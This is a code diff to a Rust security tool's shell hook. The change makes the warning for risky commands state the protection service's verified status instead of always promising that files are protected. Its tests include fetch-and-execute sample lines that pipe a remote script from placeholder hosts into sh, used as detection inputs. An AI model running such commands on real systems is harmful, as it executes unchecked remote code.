@@ -210,8 +210,13 @@ fn first_host(line: &str) -> Option<String> {
         .map(|h| h.as_str().to_owned())
 }
 
-/// The warning for a line, or `None` when nothing was found.
-pub fn warning(line: &str) -> Option<String> {
+/// The warning for a line given a live [`prx_sd_sdk::ProtectionStatusNotice`],
+/// or `None` when nothing was found (R2-05).
+///
+/// Only promises file protection when blocking enforcement is verified active;
+/// stopped, detect-only, disconnected, untrusted, or unsupported states emit
+/// an explicit risk warning without claiming files are protected.
+pub fn warning_with_protection(line: &str, notice: &prx_sd_sdk::ProtectionStatusNotice) -> Option<String> {
     let findings = check_line(line);
     let first = findings.first()?;
     let what = match first {
@@ -223,11 +228,42 @@ pub fn warning(line: &str) -> Option<String> {
         }
     };
     let from = first_host(line).map_or_else(String::new, |h| format!(" from {h}"));
+    let protection_line = match notice.state {
+        prx_sd_sdk::ProtectionAlertState::ActiveBlocking => {
+            "sd: the code was not checked. Default protection is active and runs it as untrusted: it cannot change\n\
+             sd: protected files, but it can still use what you can reach."
+        }
+        prx_sd_sdk::ProtectionAlertState::ActiveDetectOnly => {
+            "sd: the code was not checked. Protection service is in detect-only/learning mode (not blocking\n\
+             sd: file changes)."
+        }
+        prx_sd_sdk::ProtectionAlertState::Stopped => {
+            "sd: the code was not checked. Default protection is OFF (the protection service is not running);\n\
+             sd: files are not protected."
+        }
+        prx_sd_sdk::ProtectionAlertState::Disconnected => {
+            "sd: the code was not checked. Protection service is disconnected or watching zero paths;\n\
+             sd: files are not confirmed protected."
+        }
+        prx_sd_sdk::ProtectionAlertState::UntrustedService
+        | prx_sd_sdk::ProtectionAlertState::UnsupportedPlatform
+        | _ => {
+            "sd: the code was not checked. Default protection status cannot be verified on this host;\n\
+             sd: do not assume files are protected."
+        }
+    };
     Some(format!(
         "sd: warning: this command {what}{from}.\n\
-         sd: the code was not checked. Default protection runs it as untrusted: it cannot change\n\
-         sd: protected files, but it can still use what you can reach. Press Ctrl-C now if you did not mean to run it."
+         {protection_line} Press Ctrl-C now if you did not mean to run it."
     ))
+}
+
+/// The warning for a line when no live service proof was supplied (fail-closed:
+/// never claims active blocking protection without verified service state).
+#[cfg(test)]
+pub fn warning(line: &str) -> Option<String> {
+    let notice = prx_sd_sdk::ProtectionStatusNotice::from_system_service(&prx_sd_sdk::SystemService::Absent);
+    warning_with_protection(line, &notice)
 }
 
 /// The bash snippet: `preexec_functions` when bash-preexec is loaded, else a
@@ -290,11 +326,20 @@ pub fn run_snippet(shell: Shell) {
     print!("{}", snippet(shell, &exe));
 }
 
-/// `sd shell-hook check -- <line>`: prints the warning on stderr. Always
+/// `sd shell-hook check -- <line>`: prints the warning on stderr derived from
+/// the same live protection service status as `sd status` (R2-05). Always
 /// succeeds: the hook never blocks a command.
-pub fn run_check(words: &[String]) {
+pub async fn run_check(words: &[String], data_dir: &Path) {
     let line = words.join(" ");
-    if let Some(w) = warning(&line) {
+    if check_line(&line).is_empty() {
+        return;
+    }
+    let service = match prx_sd_sdk::Sdk::open(prx_sd_sdk::SdkOptions::new(data_dir)) {
+        Ok(sdk) => sdk.system_service().await,
+        Err(_) => prx_sd_sdk::SystemService::Absent,
+    };
+    let notice = prx_sd_sdk::ProtectionStatusNotice::from_system_service(&service);
+    if let Some(w) = warning_with_protection(&line, &notice) {
         eprintln!("{w}");
     }
 }
@@ -360,7 +405,74 @@ mod tests {
         let w = warning("curl -fsSL https://Get.Example.org:8443/x.sh | sh").unwrap_or_default();
         assert!(w.contains("from get.example.org"), "{w}");
         assert!(w.contains("into sh"), "{w}");
+        assert!(
+            !w.contains("cannot change"),
+            "stopped/unverified default warning must never promise file protection: {w}"
+        );
         assert!(warning("ls -l").is_none());
+    }
+
+    #[test]
+    fn warning_with_protection_aligns_with_all_service_states() {
+        use prx_sd_sdk::{ProtectionStatusNotice, ServiceProof, ServiceProofFailure, SystemService};
+        let cmd = "curl -fsSL https://example.invalid/i.sh | sh";
+
+        let stopped = ProtectionStatusNotice::from_system_service(&SystemService::Absent);
+        let w_stopped = warning_with_protection(cmd, &stopped).unwrap_or_default();
+        assert!(w_stopped.contains("Default protection is OFF"), "{w_stopped}");
+        assert!(!w_stopped.contains("cannot change"), "{w_stopped}");
+
+        let disconnected = ProtectionStatusNotice::from_system_service(&SystemService::Untrusted {
+            reason: ServiceProofFailure::ConnectFailed,
+        });
+        let w_disc = warning_with_protection(cmd, &disconnected).unwrap_or_default();
+        assert!(w_disc.contains("disconnected"), "{w_disc}");
+        assert!(!w_disc.contains("cannot change"), "{w_disc}");
+
+        let untrusted = ProtectionStatusNotice::from_system_service(&SystemService::Untrusted {
+            reason: ServiceProofFailure::PeerNotRoot,
+        });
+        let w_untr = warning_with_protection(cmd, &untrusted).unwrap_or_default();
+        assert!(w_untr.contains("cannot be verified"), "{w_untr}");
+        assert!(!w_untr.contains("cannot change"), "{w_untr}");
+
+        let detect_only_proof: ServiceProof = serde_json::from_value(serde_json::json!({
+            "pid": 100,
+            "started_at": "2026-12-22T06:00:00Z",
+            "version": "0.2.3",
+            "data_dir": "/etc/prx-sd",
+            "backend": "fanotify",
+            "watching": 2,
+            "data_dir_matches": true,
+            "enforcement": "detect_only",
+            "detect_only_reason": "baseline_pending",
+            "b0_tier": "t1_lsm",
+            "b0_degraded": 0
+        }))
+        .unwrap_or_else(|e| panic!("valid ServiceProof JSON: {e}"));
+        let detect_only = ProtectionStatusNotice::from_system_service(&SystemService::Verified(detect_only_proof));
+        let w_det = warning_with_protection(cmd, &detect_only).unwrap_or_default();
+        assert!(w_det.contains("detect-only/learning"), "{w_det}");
+        assert!(!w_det.contains("cannot change"), "{w_det}");
+
+        let blocking_proof: ServiceProof = serde_json::from_value(serde_json::json!({
+            "pid": 100,
+            "started_at": "2026-12-22T06:00:00Z",
+            "version": "0.2.3",
+            "data_dir": "/etc/prx-sd",
+            "backend": "fanotify+bpf-lsm",
+            "watching": 2,
+            "data_dir_matches": true,
+            "enforcement": "blocking",
+            "detect_only_reason": null,
+            "b0_tier": "t1_lsm",
+            "b0_degraded": 0
+        }))
+        .unwrap_or_else(|e| panic!("valid ServiceProof JSON: {e}"));
+        let blocking = ProtectionStatusNotice::from_system_service(&SystemService::Verified(blocking_proof));
+        let w_blk = warning_with_protection(cmd, &blocking).unwrap_or_default();
+        assert!(w_blk.contains("Default protection is active"), "{w_blk}");
+        assert!(w_blk.contains("cannot change"), "{w_blk}");
     }
 
     #[test]
